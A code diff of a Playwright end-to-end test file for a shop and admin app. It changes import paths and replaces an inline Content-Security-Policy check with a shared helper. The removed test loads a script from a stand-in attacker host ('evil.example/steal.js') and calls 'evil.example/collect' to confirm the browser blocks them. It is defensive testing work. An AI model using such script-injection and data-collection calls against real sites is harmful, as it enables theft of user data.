@@ -1,8 +1,9 @@
-import { listSeriousProblems } from "../support/accessibility.ts";
-import { readDemoAdmin } from "../support/admin-session.ts";
-import { apiAddress, adminAddress, siteAddress } from "../support/settings.ts";
-import { expect, test } from "../support/shop-test.ts";
-import { makeTimeCode, waitForNextCode } from "../support/time-code.ts";
+import { listSeriousProblems } from "../../support/accessibility.ts";
+import { readDemoAdmin } from "../../support/admin-session.ts";
+import { expectNoForeignCode } from "../../support/foreign-code.ts";
+import { apiAddress, adminAddress, siteAddress } from "../../support/settings.ts";
+import { expect, test } from "../../support/shop-test.ts";
+import { makeTimeCode, waitForNextCode } from "../../support/time-code.ts";
 
 test("an admin signs in with a code, and scripts find nothing to steal", async ({
   page,
@@ -47,38 +48,9 @@ test("an admin signs in with a code, and scripts find nothing to steal", async (
   await expect(page.getByLabel(texts.account.password)).toBeVisible();
 });
 
-for (const [appName, appAddress] of [
-  ["shop", siteAddress],
-  ["admin app", adminAddress],
-] as const) {
-  test(`the ${appName} runs no scripts of other sites, and nobody can frame it`, async ({ page }) => {
-    await page.route("https://evil.example/**", (scriptRoute) =>
-      scriptRoute.fulfill({ contentType: "text/javascript", body: "window.wasHacked = true" }),
-    );
-    const pageAnswer = await page.goto(appAddress);
-    expect(pageAnswer?.headers()["content-security-policy"]).toContain("frame-ancestors 'none'");
-    const refusedRules = await page.evaluate(async () => {
-      const foundRules: string[] = [];
-      document.addEventListener("securitypolicyviolation", ({ effectiveDirective }) =>
-        foundRules.push(effectiveDirective),
-      );
-      const foreignScript = document.createElement("script");
-      foreignScript.src = "https://evil.example/steal.js";
-      const inlineScript = document.createElement("script");
-      inlineScript.textContent = "window.wasHacked = true";
-      document.body.append(foreignScript, inlineScript);
-      await fetch("https://evil.example/collect").catch(() => undefined);
-      await new Promise((resolve) => setTimeout(resolve, 200));
-      return foundRules;
-    });
-    // Twice each: the rules are in the page and in its header.
-    expect(refusedRules.sort()).toEqual([
-      ...Array.from({ length: 2 }, () => "connect-src"),
-      ...Array.from({ length: 4 }, () => "script-src-elem"),
-    ]);
-    expect(await page.evaluate(() => "wasHacked" in window)).toBe(false);
-  });
-}
+test("the admin app runs no scripts of other sites, and nobody can frame it", async ({ page }) => {
+  await expectNoForeignCode(page, adminAddress);
+});
 
 test("the sign-in and the setup are usable by everyone", async ({ page, texts }) => {
   await page.goto(adminAddress);
